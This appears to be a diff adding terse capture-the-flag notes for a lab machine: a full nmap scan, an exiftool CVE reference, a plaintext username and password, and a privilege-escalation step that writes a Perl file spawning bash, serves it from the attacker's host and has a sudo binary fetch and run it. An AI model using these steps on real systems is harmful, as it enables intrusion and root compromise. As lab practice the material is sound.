@@ -1,0 +1,12 @@
+$ nmap -sC -sV -Pn -p- 10.10.11.197
+port 80: uploading files
+→ exiftool 12.37
+CVE-2022-23925
+www-data: evtx_dump.py
+
+user: smorton
+pass: Def@ultf0r3nz!csPa$$
+
+$ echo 'system "/bin/bash";' > shell.pl
+$ sudo python3 -m http.server 80
+smorton$ sudo /usr/bin/binary http://10.10.14./shell.pl lDnxUysaQn
